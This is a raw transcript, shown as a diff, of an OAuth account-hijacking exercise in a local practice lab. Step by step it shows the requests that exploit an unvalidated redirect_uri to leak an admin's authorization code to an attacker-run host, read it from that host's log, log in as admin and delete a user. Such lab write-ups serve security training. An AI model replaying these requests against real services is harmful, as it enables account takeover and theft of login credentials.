@@ -1,0 +1,21 @@
+﻿OAuth account hijacking via redirect_uri — raw transcript (local lab, verified)
+
+  blog :4300  social :4300  exploit :4300 (access log)
+
+--- STEP 2: redirect_uri NOT validated ---
+GET /auth?client_id=...&redirect_uri=http://exploit.lvh.me:4300/leak&response_type=code...
+-> 302 Location: http://exploit.lvh.me:4300/leak?code=f3fed749fe542134639c623b5da923d2
+
+--- STEP 3: victim (admin) loads the iframe ---
+victim GET /auth?...redirect_uri=http://exploit.lvh.me:4300/leak...
+-> 302 Location: .../leak?code=6da8a7316243d81ed9356589a593c37b (admin's code!)
+
+--- STEP 4: exploit access log ---
+GET /log -> [ ... /leak?code=f3fed7..., /leak?code=6da8a... ]
+
+--- STEP 5: use the stolen code ---
+GET /oauth-callback?code=6da8a7316243d81ed9356589a593c37b
+-> 200 Logged in as <b>admin</b>
+
+--- STEP 6 ---
+GET /admin/delete?username=carlos -> 200 Congratulations, you solved the lab!
